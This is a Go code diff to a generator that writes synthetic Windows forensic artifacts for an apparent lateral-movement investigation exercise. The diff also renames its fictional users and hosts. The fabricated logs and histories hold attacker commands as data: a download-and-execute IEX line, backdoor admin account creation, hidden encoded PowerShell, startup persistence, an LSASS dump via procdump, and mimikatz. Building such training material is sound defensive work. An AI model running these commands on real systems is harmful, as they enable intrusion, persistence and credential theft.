@@ -25,9 +25,9 @@ func (v pfVolume) device() string {
 }
 
 var (
-	aliceC = pfVolume{lateraldemo0().Add(-400 * 24 * time.Hour).Add(9*time.Hour + 12*time.Minute + 33*time.Second), sysSerial}
-	srvC   = pfVolume{lateraldemo0().Add(-700 * 24 * time.Hour).Add(14*time.Hour + 2*time.Minute + 7*time.Second), srvSerial}
-	stick  = pfVolume{lateraldemo0().Add(-50 * 24 * time.Hour).Add(9 * time.Hour), usbSerial}
+	icarusC = pfVolume{lateraldemo0().Add(-400 * 24 * time.Hour).Add(9*time.Hour + 12*time.Minute + 33*time.Second), sysSerial}
+	srvC    = pfVolume{lateraldemo0().Add(-700 * 24 * time.Hour).Add(14*time.Hour + 2*time.Minute + 7*time.Second), srvSerial}
+	stick   = pfVolume{lateraldemo0().Add(-50 * 24 * time.Hour).Add(9 * time.Hour), usbSerial}
 )
 
 // prefetch writes an uncompressed Windows 10 (format 30) prefetch file: the
@@ -67,7 +67,19 @@ func prefetch(exe string, hash uint32, runs []time.Time, files []string, vols []
 		block = append(block, wideZ(v.device())...)
 	}
 	b = append(b, block...)
+	// The program's own path (Windows 10 and later), one of the files it
+	// loaded: its offset from the file's start, and its size in bytes plus 4.
+	exePath, exeSize := 0, 0
+	for _, f := range files {
+		if strings.HasSuffix(f, `\`+strings.ToUpper(exe)) {
+			exePath, exeSize = len(b), len(wide(f))+4
+			b = append(b, wideZ(f)...)
+			break
+		}
+	}
 	fi := b[header:]
+	le.PutUint32(fi[128:], uint32(exePath))
+	le.PutUint32(fi[132:], uint32(exeSize))
 	le.PutUint32(fi[0:], uint32(metricsAt))
 	le.PutUint32(fi[4:], uint32(len(files)))
 	le.PutUint32(fi[16:], uint32(namesAt))
@@ -136,41 +148,41 @@ func stamp14(t time.Time) string { return t.Format("20060102150405") }
 
 func transcript() []byte {
 	cmd := func(t time.Time, prompt string, output ...string) []string {
-		l := []string{"**********************", "Command start time: " + stamp14(t), "**********************", `PS C:\Users\alice> ` + prompt}
+		l := []string{"**********************", "Command start time: " + stamp14(t), "**********************", `PS C:\Users\icarus> ` + prompt}
 		return append(l, output...)
 	}
 	lines := []string{
 		"**********************",
 		"Windows PowerShell transcript start",
-		"Start time: " + stamp14(alice("10:49:02")),
-		`Username: CORP\alice`,
-		`RunAs User: CORP\alice`,
+		"Start time: " + stamp14(icarus("10:49:02")),
+		`Username: OLYMPUS\icarus`,
+		`RunAs User: OLYMPUS\icarus`,
 		"Configuration Name: ",
-		"Machine: WS-ALICE (Microsoft Windows NT 10.0.26100.0)",
+		"Machine: WS-ICARUS (Microsoft Windows NT 10.0.26100.0)",
 		`Host Application: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe`,
 		"Process ID: 6120",
 		"PSVersion: 5.1.26100.2161",
 		"PSEdition: Desktop",
 		"**********************",
-		`Transcript started, output file is C:\Users\alice\Documents\PowerShell_transcript.WS-ALICE.Qx7kP2aV.20261120105202.txt`,
+		`Transcript started, output file is C:\Users\icarus\Documents\PowerShell_transcript.WS-ICARUS.Qx7kP2aV.20261120105202.txt`,
 	}
-	lines = append(lines, cmd(alice("10:49:05"), "whoami /priv", "", "PRIVILEGES INFORMATION", "----------------------", "SeShutdownPrivilege           Shut down the system         Disabled")...)
-	lines = append(lines, cmd(alice("10:49:40"), "Get-LocalGroupMember Administrators", "", "ObjectClass Name                 PrincipalSource", "User        WS-ALICE\\Administrator Local", "User        WS-ALICE\\support       Local")...)
-	lines = append(lines, cmd(alice("10:50:01"), "Invoke-Command -ComputerName SRV-FILE01 -ScriptBlock { hostname }", "SRV-FILE01")...)
-	lines = append(lines, cmd(alice("10:51:04"), "powershell -nop -w hidden -enc "+encoded)...)
-	lines = append(lines, cmd(alice("10:52:20"), "Stop-Transcript")...)
-	lines = append(lines, "**********************", "Windows PowerShell transcript end", "End time: "+stamp14(alice("10:52:20")), "**********************")
+	lines = append(lines, cmd(icarus("10:49:05"), "whoami /priv", "", "PRIVILEGES INFORMATION", "----------------------", "SeShutdownPrivilege           Shut down the system         Disabled")...)
+	lines = append(lines, cmd(icarus("10:49:40"), "Get-LocalGroupMember Administrators", "", "ObjectClass Name                 PrincipalSource", "User        WS-ICARUS\\Administrator Local", "User        WS-ICARUS\\prometheus       Local")...)
+	lines = append(lines, cmd(icarus("10:50:01"), "Invoke-Command -ComputerName SRV-DELPHI -ScriptBlock { hostname }", "SRV-DELPHI")...)
+	lines = append(lines, cmd(icarus("10:51:04"), "powershell -nop -w hidden -enc "+encoded)...)
+	lines = append(lines, cmd(icarus("10:52:20"), "Stop-Transcript")...)
+	lines = append(lines, "**********************", "Windows PowerShell transcript end", "End time: "+stamp14(icarus("10:52:20")), "**********************")
 	return crlf(lines...)
 }
 
 func history() []byte {
 	return crlf(
-		"Get-ChildItem C:\\Users\\alice\\Downloads",
-		"net user support Spring2026! /add",
-		"net localgroup administrators support /add",
+		"Get-ChildItem C:\\Users\\icarus\\Downloads",
+		"net user prometheus Spring2026! /add",
+		"net localgroup administrators prometheus /add",
 		"whoami /priv",
 		"Get-LocalGroupMember Administrators",
-		"Invoke-Command -ComputerName SRV-FILE01 -ScriptBlock { hostname }",
+		"Invoke-Command -ComputerName SRV-DELPHI -ScriptBlock { hostname }",
 		"powershell -nop -w hidden -enc "+encoded,
 		"Stop-Transcript",
 	)
@@ -179,12 +191,12 @@ func history() []byte {
 func mplog() []byte {
 	l := func(t time.Time, rest string) string { return t.Format("2006-01-02T15:04:05.000") + " " + rest }
 	return utf16File(strings.Join([]string{
-		l(alice("08:40:00").Add(120*time.Millisecond), "[RTP] Setting real-time protection state, hr=0x0"),
-		l(alice("08:47:05").Add(512*time.Millisecond), `Engine:Setting original file name "mimi.zip" for "c:\users\alice\downloads\mimi.zip", hr=0x0`),
-		l(alice("08:47:06").Add(3*time.Millisecond), `DETECTIONEVENT MPSOURCE_REALTIME HackTool:Win64/Mikatz!dha file:C:\Users\alice\Downloads\mimi.zip;`),
-		l(alice("08:47:07").Add(250*time.Millisecond), `DETECTION_CLEANEVENT MPSOURCE_REALTIME MP_THREAT_ACTION_QUARANTINE 0x00000000 HackTool:Win64/Mikatz!dha file:C:\Users\alice\Downloads\mimi.zip;`),
-		l(alice("10:51:05").Add(100*time.Millisecond), `Engine:command line reported as lowfi: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe(powershell.exe -nop -w hidden -enc `+encoded+`)`),
-		l(alice("10:52:00"), "[Cloud] End of cloud report"),
+		l(icarus("08:40:00").Add(120*time.Millisecond), "[RTP] Setting real-time protection state, hr=0x0"),
+		l(icarus("08:47:05").Add(512*time.Millisecond), `Engine:Setting original file name "mimi.zip" for "c:\users\icarus\downloads\mimi.zip", hr=0x0`),
+		l(icarus("08:47:06").Add(3*time.Millisecond), `DETECTIONEVENT MPSOURCE_REALTIME HackTool:Win64/Mikatz!dha file:C:\Users\icarus\Downloads\mimi.zip;`),
+		l(icarus("08:47:07").Add(250*time.Millisecond), `DETECTION_CLEANEVENT MPSOURCE_REALTIME MP_THREAT_ACTION_QUARANTINE 0x00000000 HackTool:Win64/Mikatz!dha file:C:\Users\icarus\Downloads\mimi.zip;`),
+		l(icarus("10:51:05").Add(100*time.Millisecond), `Engine:command line reported as lowfi: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe(powershell.exe -nop -w hidden -enc `+encoded+`)`),
+		l(icarus("10:52:00"), "[Cloud] End of cloud report"),
 	}, "\r\n") + "\r\n")
 }
 
@@ -201,24 +213,24 @@ func recycled(path string, size uint64, deleted time.Time) []byte {
 
 // ---- a PowerShell log with older records in its unused space ----
 
-// powershellLog is alice's PowerShell Operational log after it was cleared
+// powershellLog is icarus's PowerShell Operational log after it was cleared
 // at 12:14: one live record, and in the space after it the script blocks
 // logged before, not yet written over.
 func powershellLog() ([]byte, error) {
 	block := func(t time.Time, text string, id string) evtxw.Record {
 		return evtxw.Record{
 			Provider: "Microsoft-Windows-PowerShell", ProviderGUID: "{A0C1853B-5C40-4B15-8766-3CF1C58F985A}", EventID: 4104, Version: 1, Level: 5, Task: 2,
-			Time: t, ProcessID: 6120, ThreadID: 6344, Channel: "Microsoft-Windows-PowerShell/Operational", Computer: "WS-ALICE.corp.example",
+			Time: t, ProcessID: 6120, ThreadID: 6344, Channel: "Microsoft-Windows-PowerShell/Operational", Computer: "WS-ICARUS.olympus.example",
 			UserSID: "S-1-5-21-1004336348-1177238915-682003330-1104",
 			Data: []evtxw.KV{{Name: "MessageNumber", Value: uint32(1)}, {Name: "MessageTotal", Value: uint32(1)},
 				{Name: "ScriptBlockText", Value: text}, {Name: "ScriptBlockId", Value: id}, {Name: "Path", Value: ""}},
 		}
 	}
 	recs := []evtxw.Record{
-		block(alice("12:16:40"), "Get-Date", "8d7c3f2a-1b4e-4c5d-9e6f-7a8b9c0d1e2f"),
-		block(alice("10:51:05"), "IEX (New-Object Net.WebClient).DownloadString('https://tools.example.com/u.ps1')", "1f2e3d4c-5b6a-4978-8a9b-0c1d2e3f4a5b"),
-		block(alice("10:51:07"), "function Invoke-Updater { Start-Process -WindowStyle Hidden C:\\Users\\alice\\AppData\\Local\\Temp\\upd.exe }", "2a3b4c5d-6e7f-4809-9a1b-2c3d4e5f6a7b"),
-		block(alice("10:51:09"), "Invoke-Updater; Remove-Item C:\\Users\\alice\\AppData\\Local\\Temp\\u.ps1", "3b4c5d6e-7f80-491a-8b2c-3d4e5f6a7b8c"),
+		block(icarus("12:16:40"), "Get-Date", "8d7c3f2a-1b4e-4c5d-9e6f-7a8b9c0d1e2f"),
+		block(icarus("10:51:05"), "IEX (New-Object Net.WebClient).DownloadString('https://tools.example.com/u.ps1')", "1f2e3d4c-5b6a-4978-8a9b-0c1d2e3f4a5b"),
+		block(icarus("10:51:07"), "function Invoke-Updater { Start-Process -WindowStyle Hidden C:\\Users\\icarus\\AppData\\Local\\Temp\\upd.exe }", "2a3b4c5d-6e7f-4809-9a1b-2c3d4e5f6a7b"),
+		block(icarus("10:51:09"), "Invoke-Updater; Remove-Item C:\\Users\\icarus\\AppData\\Local\\Temp\\u.ps1", "3b4c5d6e-7f80-491a-8b2c-3d4e5f6a7b8c"),
 	}
 	var buf bytes.Buffer
 	if err := evtxw.Write(&buf, recs); err != nil {
@@ -240,36 +252,38 @@ func powershellLog() ([]byte, error) {
 
 // ---- each host's files ----
 
-func aliceFiles(dir string) error {
-	h := "WS-ALICE/"
-	pf := prefetch("PROCDUMP64.EXE", 0x5B2E7A41, []time.Time{alice("11:53:40"), alice("08:46:02")}, []string{
-		aliceC.device() + `\WINDOWS\SYSTEM32\NTDLL.DLL`,
-		aliceC.device() + `\WINDOWS\SYSTEM32\KERNEL32.DLL`,
-		aliceC.device() + `\USERS\ALICE\DOWNLOADS\PROCDUMP64.EXE`,
-		aliceC.device() + `\WINDOWS\SYSTEM32\DBGHELP.DLL`,
+func icarusFiles(dir string) error {
+	h := "WS-ICARUS/"
+	pf := prefetch("PROCDUMP64.EXE", 0x5B2E7A41, []time.Time{icarus("11:53:40"), icarus("08:46:02")}, []string{
+		icarusC.device() + `\WINDOWS\SYSTEM32\NTDLL.DLL`,
+		icarusC.device() + `\WINDOWS\SYSTEM32\KERNEL32.DLL`,
+		icarusC.device() + `\USERS\ICARUS\DOWNLOADS\PROCDUMP64.EXE`,
+		icarusC.device() + `\WINDOWS\SYSTEM32\DBGHELP.DLL`,
 		stick.device() + `\TOOLS\LSASS.DMP`,
-	}, []pfVolume{aliceC, stick})
-	pwsh := prefetch("POWERSHELL.EXE", 0x022A4B57, []time.Time{alice("10:51:04"), alice("10:49:01"), alice("08:31:55")}, []string{
-		aliceC.device() + `\WINDOWS\SYSTEM32\NTDLL.DLL`,
-		aliceC.device() + `\WINDOWS\SYSTEM32\WINDOWSPOWERSHELL\V1.0\POWERSHELL.EXE`,
-		aliceC.device() + `\USERS\ALICE\APPDATA\LOCAL\TEMP\U.PS1`,
-	}, []pfVolume{aliceC})
+	}, []pfVolume{icarusC, stick})
+	pwsh := prefetch("POWERSHELL.EXE", 0x022A4B57, []time.Time{icarus("10:51:04"), icarus("10:49:01"), icarus("08:31:55")}, []string{
+		icarusC.device() + `\WINDOWS\SYSTEM32\NTDLL.DLL`,
+		icarusC.device() + `\WINDOWS\SYSTEM32\WINDOWSPOWERSHELL\V1.0\POWERSHELL.EXE`,
+		icarusC.device() + `\USERS\ICARUS\APPDATA\LOCAL\TEMP\U.PS1`,
+	}, []pfVolume{icarusC})
 	pslog, err := powershellLog()
 	if err != nil {
 		return err
 	}
 	files := map[string][]byte{
-		`Windows/Prefetch/PROCDUMP64.EXE-5B2E7A41.pf`:                              pf,
-		`Windows/Prefetch/POWERSHELL.EXE-022A4B57.pf`:                              pwsh,
-		`Users/alice/AppData/Roaming/Microsoft/Windows/Recent/Q3 results.xlsx.lnk`: artw.Shortcut(`\\SRV-FILE01\Finance\Q3 results.xlsx`, alice("11:50:20")),
-		`Users/alice/AppData/Roaming/Microsoft/Windows/Start Menu/Programs/Startup/Updater.lnk`: shortcut(
-			`C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe`, `C:\Users\alice`, "-nop -w hidden -enc "+encoded, time.Time{}),
-		`Users/alice/Documents/PowerShell_transcript.WS-ALICE.Qx7kP2aV.20261120104902.txt`:            transcript(),
-		`Users/alice/AppData/Roaming/Microsoft/Windows/PowerShell/PSReadLine/ConsoleHost_history.txt`: history(),
-		`Windows/System32/winevt/Logs/Microsoft-Windows-PowerShell%4Operational.evtx`:                 pslog,
-		`ProgramData/Microsoft/Windows Defender/Support/MPLog-20261015-090112.log`:                    mplog(),
-		`Users/alice/Downloads/procdump64.exe.Zone.Identifier`:                                        []byte("[ZoneTransfer]\r\nZoneId=3\r\nReferrerUrl=https://tools.example.com/downloads/\r\nHostUrl=https://tools.example.com/downloads/procdump64.exe\r\n"),
-		`$Recycle.Bin/` + fmt.Sprintf("%s-%d", domainSID, aliceRID) + `/$IR8Q2ZK.exe`:                 recycled(`C:\Users\alice\Downloads\procdump64.exe`, 431232, alice("12:02:10")),
+		`Windows/Prefetch/PROCDUMP64.EXE-5B2E7A41.pf`:                               pf,
+		`Windows/Prefetch/POWERSHELL.EXE-022A4B57.pf`:                               pwsh,
+		`Users/icarus/AppData/Roaming/Microsoft/Windows/Recent/Q3 results.xlsx.lnk`: artw.Shortcut(`\\SRV-DELPHI\Finance\Q3 results.xlsx`, icarus("11:50:20")),
+		`Users/icarus/AppData/Roaming/Microsoft/Windows/Start Menu/Programs/Startup/Updater.lnk`: shortcut(
+			`C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe`, `C:\Users\icarus`, "-nop -w hidden -enc "+encoded, time.Time{}),
+		`Users/icarus/Documents/PowerShell_transcript.WS-ICARUS.Qx7kP2aV.20261120104902.txt`:                                    transcript(),
+		`Users/icarus/AppData/Roaming/Microsoft/Windows/PowerShell/PSReadLine/ConsoleHost_history.txt`:                          history(),
+		`Windows/System32/winevt/Logs/Microsoft-Windows-PowerShell%4Operational.evtx`:                                           pslog,
+		`ProgramData/Microsoft/Windows Defender/Support/MPLog-20261015-090112.log`:                                              mplog(),
+		`ProgramData/Microsoft/Windows Defender/Scans/History/Service/DetectionHistory/02/7D2E4A19-5C3B-4F8A-9E1D-2C3B4A596877`: detectionRecord(),
+		`$MFT`: mft(),
+		`Users/icarus/Downloads/procdump64.exe.Zone.Identifier`:                        []byte("[ZoneTransfer]\r\nZoneId=3\r\nReferrerUrl=https://tools.example.com/downloads/\r\nHostUrl=https://tools.example.com/downloads/procdump64.exe\r\n"),
+		`$Recycle.Bin/` + fmt.Sprintf("%s-%d", domainSID, icarusRID) + `/$IR8Q2ZK.exe`: recycled(`C:\Users\icarus\Downloads\procdump64.exe`, 431232, icarus("12:02:10")),
 	}
 	for rel, data := range files {
 		if err := put(dir, h+rel, data); err != nil {
@@ -285,7 +299,7 @@ func serverFiles(dir string) error {
 		srvC.device() + `\WINDOWS\TEMP\SVCUPD.EXE`,
 		stick.device() + `\TOOLS\SVCUPD.EXE`,
 	}, []pfVolume{srvC, stick})
-	return put(dir, "SRV-FILE01/Windows/Prefetch/SVCUPD.EXE-3A1F2C4D.pf", pf)
+	return put(dir, "SRV-DELPHI/Windows/Prefetch/SVCUPD.EXE-3A1F2C4D.pf", pf)
 }
 
 func dcFiles(dir string) error {
@@ -294,7 +308,7 @@ func dcFiles(dir string) error {
 		`<Task version="1.2" xmlns="http://schemas.microsoft.com/windows/2004/02/mit/task">`,
 		`  <RegistrationInfo>`,
 		`    <Date>2026-11-20T11:20:31</Date>`,
-		`    <Author>CORP\svc_backup</Author>`,
+		`    <Author>OLYMPUS\svc_hermes</Author>`,
 		`    <URI>\Cleanup</URI>`,
 		`  </RegistrationInfo>`,
 		`  <Triggers>`,
@@ -316,7 +330,7 @@ func dcFiles(dir string) error {
 		`  </Actions>`,
 		`</Task>`,
 	}, "\r\n") + "\r\n"
-	return put(dir, "DC01/Windows/System32/Tasks/Cleanup", utf16File(task))
+	return put(dir, "DC-OLYMPUS/Windows/System32/Tasks/Cleanup", utf16File(task))
 }
 
 func lateraldemo0() time.Time { return at("00:00:00") }
